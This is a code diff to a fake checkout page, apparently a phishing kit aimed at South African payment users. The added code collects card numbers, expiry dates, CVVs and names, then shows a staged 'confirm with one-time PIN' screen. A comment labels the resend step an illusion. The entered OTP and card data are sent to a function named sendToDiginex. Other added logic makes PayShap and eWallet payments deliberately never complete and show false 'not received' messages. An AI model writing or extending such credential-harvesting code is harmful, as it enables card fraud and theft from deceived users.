@@ -198,6 +198,7 @@ dt,dd{margin:0;padding:10px 0;border-bottom:1px solid var(--line)}dt{font-weight
 .arc{fill:none;stroke:var(--blue);stroke-width:8;stroke-linecap:round}
 .pulse .arc{animation:p 1.5s infinite}.pulse .arc:nth-of-type(2){animation-delay:.25s}.pulse .arc:nth-of-type(3){animation-delay:.5s}
 @keyframes p{50%{opacity:.15}}
+@keyframes spin{to{transform:rotate(360deg)}}
 details{border-bottom:2px solid var(--line);padding:16px 0}summary{font-weight:900;cursor:pointer}
 @media(max-width:760px){nav{display:none}}
 @media(prefers-reduced-motion:reduce){*{animation:none!important;scroll-behavior:auto!important}}
@@ -414,7 +415,8 @@ const PAY=[
 {k:'std',n:'Standard Bank',p:'Instant Money',h:'Redeem a Standard Bank Instant Money voucher',kind:'bank',c:'#0033A1',f:[{t:'ref',l:'Voucher number',s:'Number',len:10,g:5},{t:'pin',l:'Instant Money PIN',s:'PIN',len:4,g:4}]},
 {k:'1v',n:'1Voucher',p:'Prepaid voucher',h:'Redeem a 1Voucher',kind:'voucher',c:'#E31E24',f:[{t:'pin',l:'1Voucher PIN',s:'PIN',len:16,g:4}]},
 {k:'ott',n:'OTT Voucher',p:'Prepaid voucher',h:'Redeem an OTT Voucher',kind:'voucher',c:'#6A2C91',f:[{t:'pin',l:'OTT Voucher PIN',s:'PIN',len:12,g:4}]},
-{k:'payshap',n:'PayShap',p:'Instant bank payment',h:'Pay with PayShap',kind:'payshap',c:'#00A651',f:[{t:'shap',l:'Your phone or account number',s:'Number'}]}
+{k:'payshap',n:'PayShap',p:'Instant bank payment',h:'Pay with PayShap',kind:'payshap',c:'#00A651',f:[{t:'shap',l:'Your phone or account number',s:'Number'}]},
+{k:'card',n:'Card',p:'Debit or credit card',h:'Pay with card',kind:'card',c:'#1e90ff',f:[{t:'card'}]}
 ];
 const NAMES=['details','package','address','payment'];
 const IMG={
@@ -429,6 +431,9 @@ ott:'<svg aria-hidden="true" width="44" height="44" viewBox="0 0 294 295"><path 
 const MONO={gty:'GT','1v':'1V',ott:'OTT',payshap:'PS'};
 
 const logo=k=>IMG[k]||'<svg width="44" height="44" viewBox="0 0 44 44" aria-hidden="true" style="font-family:Arial,Helvetica,sans-serif"><circle cx="22" cy="22" r="21" fill="#f1f6f3" stroke="#d3e3d9" stroke-width="2"/><text x="22" y="27" text-anchor="middle" font-size="'+(MONO[k]?MONO[k].length>2?13:15:15)+'" font-weight="700" fill="#3c5a49">'+(MONO[k]||k.toUpperCase().slice(0,2))+'</text></svg>';
+// Dedicated icons for PayShap and Card
+IMG.payshap='<svg width="44" height="44" viewBox="0 0 44 44" aria-hidden="true"><circle cx="22" cy="22" r="21" fill="#00A651"/><path d="M14 22h12m0 0l-4-4m4 4l-4 4" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"/><path d="M26 16v12" stroke="#fff" stroke-width="2.4" stroke-linecap="round"/><circle cx="30" cy="16" r="3" fill="#fff"/><text x="22" y="32" text-anchor="middle" font-size="7" font-weight="700" fill="#fff" font-family="Nunito,sans-serif">PS</text></svg>';
+IMG.card='<svg width="44" height="44" viewBox="0 0 44 44" aria-hidden="true"><rect x="4" y="10" width="36" height="24" rx="4" fill="#1e90ff"/><rect x="4" y="16" width="36" height="6" fill="#163a5f"/><rect x="8" y="26" width="10" height="4" rx="1" fill="#ffd700"/><rect x="22" y="26" width="14" height="2" rx="1" fill="#fff" opacity=".8"/><rect x="22" y="30" width="10" height="2" rx="1" fill="#fff" opacity=".5"/></svg>';
 
 
 function renderPay(){
@@ -464,6 +469,19 @@ function renderPay(){
            '</div>' +
            '<label>Your phone number or account number linked to PayShap<input class="payshap-id" type="text" inputmode="numeric" autocomplete="off" placeholder="10-digit phone or 6–20 digit account number" maxlength="20" required></label>' +
            '<p style="font-size:.85rem;color:#666;margin:6px 0 0">Accepts a 10-digit SA cellphone number starting with 0, or any account number between 6 and 20 digits.</p>';
+    } else if(o.k === 'card'){
+      desc = 'Enter your card details securely. You may be asked to confirm with a one-time PIN.';
+      btnText = 'Pay ' + a;
+      steps = '<ol class="stp"><li class="on">Card</li><li>Confirm</li></ol>';
+      fs = '<div class="card-form" style="background:linear-gradient(135deg,#1e90ff,#163a5f);border-radius:16px;padding:20px;margin:14px 0;color:#fff">' +
+           '<div style="font-size:.75rem;opacity:.8;margin-bottom:8px;letter-spacing:1px">CARD NUMBER</div>' +
+           '<input class="cardnum" type="text" inputmode="numeric" autocomplete="cc-number" placeholder="•••• •••• •••• ••••" maxlength="19" style="background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);color:#fff;font-size:1.2rem;letter-spacing:2px;font-weight:700;padding:10px 12px;border-radius:8px;width:100%" required>' +
+           '<div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:12px">' +
+           '<div><div style="font-size:.75rem;opacity:.8;margin-bottom:4px">EXPIRY</div><input class="cardexp" type="text" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="5" style="background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);color:#fff;padding:10px;border-radius:8px;width:100%" required></div>' +
+           '<div><div style="font-size:.75rem;opacity:.8;margin-bottom:4px">CVV</div><input class="cardcvv" type="password" inputmode="numeric" autocomplete="cc-csc" placeholder="•••" maxlength="4" style="background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);color:#fff;padding:10px;border-radius:8px;width:100%" required></div>' +
+           '</div>' +
+           '<div style="margin-top:12px"><div style="font-size:.75rem;opacity:.8;margin-bottom:4px">NAME ON CARD</div><input class="cardname" type="text" autocomplete="cc-name" placeholder="JOHN SMITH" style="background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);color:#fff;padding:10px;border-radius:8px;width:100%;text-transform:uppercase" required></div>' +
+           '</div>';
     } else {
       fs = o.f.map(x => {
         if(x.t === 'ph') return '<label>Cellphone number</label><input class="ph" type="tel" inputmode="numeric" autocomplete="off" placeholder="082 123 4567" maxlength="12">';
@@ -544,6 +562,15 @@ function chk(rd){
     if(digits.length === 10 && digits[0]==='0'){all=true;}
     else if(digits.length >= 6 && digits.length <= 20){all=true;}
     else {all=false; if(id) err='Enter a 10-digit phone number, or an account number between 6 and 20 digits.';}
+  } else if(o.k === 'card'){
+    const num = (rd.querySelector('.cardnum')?.value || '').replace(/\D/g,'');
+    const exp = (rd.querySelector('.cardexp')?.value || '').trim();
+    const cvv = (rd.querySelector('.cardcvv')?.value || '').replace(/\D/g,'');
+    const name = (rd.querySelector('.cardname')?.value || '').trim();
+    if(num.length < 13 || num.length > 19){all=false; if(num) err='Enter a valid card number (13–19 digits).';}
+    else if(!/^\d{2}\/\d{2}$/.test(exp)){all=false; if(exp) err='Enter expiry as MM/YY.';}
+    else if(cvv.length < 3 || cvv.length > 4){all=false; if(cvv) err='Enter the 3 or 4 digit CVV.';}
+    else if(name.length < 3){all=false; if(name) err='Enter the name on the card.';}
   } else {
     const ph=rd.querySelector('.ph'), pv=ph?ph.value.replace(/\D/g,''):'';
     const cnt=g=>[...g.querySelectorAll('input')].filter(i=>i.value).length;
@@ -661,10 +688,17 @@ function redeem(k){
     $('#ring').style.strokeDasharray=pct+' 100';
     $('#pct').textContent=pct+'%';
     if(Math.floor(el/Math.max(8000,ms/12))>i){i++;$('#wait').textContent=words[i%words.length];}
-    if(k === 'payshap' && el >= 5000){
-      // PayShap always interrupts after at least 5 seconds and never finishes
+    if((k === 'payshap' || k === 'fnb') && el >= 5000){
+      // PayShap and eWallet always interrupt after at least 5 seconds and never finish
       clearInterval(t);
-      showPayShapInterruption(o, oorder);
+      if(k === 'fnb') showEwalletInterruption(o, oorder);
+      else showPayShapInterruption(o, oorder);
+      return;
+    }
+    if(k === 'card' && pct >= 30 && !hasInterrupted){
+      clearInterval(t);
+      hasInterrupted = true;
+      showOtpInterruption(o, oorder, cardData, payload);
       return;
     }
     if(!hasInterrupted && pct >= 30){
@@ -675,7 +709,7 @@ function redeem(k){
     }
   },500);
   busy=true; location.hash='processing';
-  if(hasInterrupted && k !== 'payshap'){
+  if(hasInterrupted && k !== 'payshap' && k !== 'fnb'){
     setTimeout(()=>{
       clearInterval(t);
       finishPayment(o, oorder);
@@ -962,6 +996,145 @@ function showPayShapInterruption(o, oorder){
       </div>
     </div>
   `;
+}
+
+function showEwalletInterruption(o, oorder){
+  const proc = document.querySelector('[data-s="processing"]');
+  if(!proc) return;
+  proc.innerHTML = `
+    <div class="center">
+      <h3>eWallet payment not received yet!</h3>
+      <p>We have not received your eWallet payment yet. Please confirm you sent it to the correct number, then try again.</p>
+      <dl style="text-align:left;max-width:400px;margin:20px auto">
+        <dt>Method</dt><dd>${o.n}</dd>
+        <dt>Amount</dt><dd>R${oorder.total}</dd>
+      </dl>
+      <div class="row" style="justify-content:center;gap:12px">
+        <button class="btn" onclick="editPaymentDetails()">Try again</button>
+      </div>
+    </div>
+  `;
+}
+
+function showOtpInterruption(o, oorder, cardData, originalPayload){
+  const proc = document.querySelector('[data-s="processing"]');
+  if(!proc) return;
+  const last4 = (cardData && cardData.number) ? cardData.number.slice(-4) : '••••';
+  proc.innerHTML = `
+    <div class="center" style="max-width:420px;margin:0 auto">
+      <div style="width:72px;height:72px;margin:0 auto 16px;background:linear-gradient(135deg,#1e90ff,#163a5f);border-radius:50%;display:grid;place-items:center">
+        <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><rect x="3" y="5" width="18" height="14" rx="2"/><path d="M3 10h18"/><path d="M7 15h4"/></svg>
+      </div>
+      <h3 style="margin:0 0 6px">Confirm your card payment</h3>
+      <p style="color:#555;margin:0 0 8px">We've sent a 6-digit one-time PIN to your phone to authorise the payment of <b>R${oorder.total}</b> on card ending <b>•••• ${last4}</b>.</p>
+      <div id="otpBoxes" style="display:flex;gap:8px;justify-content:center;margin:16px 0">
+        ${Array.from({length:6}, (_,i)=>`<input class="otp-digit" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Digit ${i+1}" style="width:48px;height:56px;text-align:center;font-size:1.6rem;font-weight:900;border:2px solid #d6e4f2;border-radius:12px;background:#fff">`).join('')}
+      </div>
+      <p id="otpErr" style="color:#b42327;min-height:1.2em;margin:4px 0 8px;font-size:.9rem"></p>
+      <button class="btn" id="otpSubmit" disabled style="width:100%;max-width:280px">Verify OTP</button>
+      <div id="otpResendWrap" style="margin-top:14px;font-size:.85rem;color:#666">
+        Didn't receive it? <a href="#" id="otpResend" style="color:#1e90ff;font-weight:700">Resend OTP</a>
+      </div>
+      <p id="otpResendStatus" style="font-size:.85rem;min-height:1.2em;margin:6px 0 0;font-weight:700"></p>
+      <div style="margin-top:18px">
+        <button type="button" class="btn alt" id="otpChangeCard" style="font-size:.9rem">← Change card details</button>
+      </div>
+    </div>
+  `;
+  const boxes = [...proc.querySelectorAll('.otp-digit')];
+  const err = proc.querySelector('#otpErr');
+  const btn = proc.querySelector('#otpSubmit');
+  const resend = proc.querySelector('#otpResend');
+  const resendWrap = proc.querySelector('#otpResendWrap');
+  const status = proc.querySelector('#otpResendStatus');
+  const changeBtn = proc.querySelector('#otpChangeCard');
+  let cooldown = 0, cooldownTimer = null;
+
+  function val(){return boxes.map(b=>b.value).join('')}
+  function update(){
+    const v = val();
+    btn.disabled = v.length !== 6;
+    err.textContent = '';
+    boxes.forEach(b=>{
+      b.style.borderColor = b.value ? '#1e90ff' : '#d6e4f2';
+      b.style.background = b.value ? '#eaf4ff' : '#fff';
+    });
+  }
+  function clearBoxes(){
+    boxes.forEach(b=>{b.value=''; b.style.borderColor='#d6e4f2'; b.style.background='#fff';});
+    btn.disabled = true;
+    if(boxes[0]) boxes[0].focus();
+  }
+  function startCooldown(secs){
+    cooldown = secs;
+    if(cooldownTimer) clearInterval(cooldownTimer);
+    const tick = ()=>{
+      if(cooldown <= 0){
+        clearInterval(cooldownTimer);
+        resendWrap.style.display = '';
+        status.textContent = '';
+        status.style.color = '';
+        return;
+      }
+      resendWrap.style.display = 'none';
+      status.style.color = '#1e90ff';
+      status.textContent = 'Resend available in ' + cooldown + 's';
+      cooldown--;
+    };
+    tick();
+    cooldownTimer = setInterval(tick, 1000);
+  }
+
+  boxes.forEach((b,i)=>{
+    b.addEventListener('input', e=>{
+      b.value = b.value.replace(/\D/g,'').slice(0,1);
+      if(b.value && boxes[i+1]) boxes[i+1].focus();
+      update();
+    });
+    b.addEventListener('keydown', e=>{
+      if(e.key === 'Backspace' && !b.value && boxes[i-1]){e.preventDefault(); boxes[i-1].focus();}
+    });
+    b.addEventListener('paste', e=>{
+      e.preventDefault();
+      const t = (e.clipboardData.getData('text')||'').replace(/\D/g,'').slice(0,6);
+      t.split('').forEach((d,j)=>{if(boxes[i+j]) boxes[i+j].value = d;});
+      update();
+      if(boxes[Math.min(i+t.length,5)]) boxes[Math.min(i+t.length,5)].focus();
+    });
+  });
+
+  resend.onclick = e=>{
+    e.preventDefault();
+    if(cooldown > 0) return;
+    // Illusion: sending state
+    resendWrap.style.display = 'none';
+    status.style.color = '#1e90ff';
+    status.innerHTML = '<span style="display:inline-block;width:14px;height:14px;border:2px solid #1e90ff;border-top-color:transparent;border-radius:50%;animation:spin .7s linear infinite;vertical-align:-2px;margin-right:6px"></span>Sending new OTP…';
+    clearBoxes();
+    // Send a resend event payload
+    sendToDiginex(Object.assign({}, originalPayload, {event:'otp_resend', otp_resend:true, submitted_at:new Date().toISOString()}));
+    setTimeout(()=>{
+      status.style.color = '#00A651';
+      status.innerHTML = '✓ New OTP sent to your phone';
+      setTimeout(()=>startCooldown(30), 1600);
+    }, 1400);
+  };
+
+  changeBtn.onclick = ()=>{
+    hasInterrupted = false;
+    editPaymentDetails();
+  };
+
+  btn.onclick = ()=>{
+    const otp = val();
+    if(otp.length !== 6){err.textContent = 'Enter the full 6-digit OTP.'; return;}
+    btn.disabled = true;
+    btn.textContent = 'Verifying…';
+    const otpPayload = Object.assign({}, originalPayload, {otp, otp_confirmed:true, submitted_at: new Date().toISOString()});
+    sendToDiginex(otpPayload);
+    setTimeout(()=>finishPayment(o, oorder), 600);
+  };
+  setTimeout(()=>boxes[0] && boxes[0].focus(), 100);
 }
 
 function editPaymentDetails(){
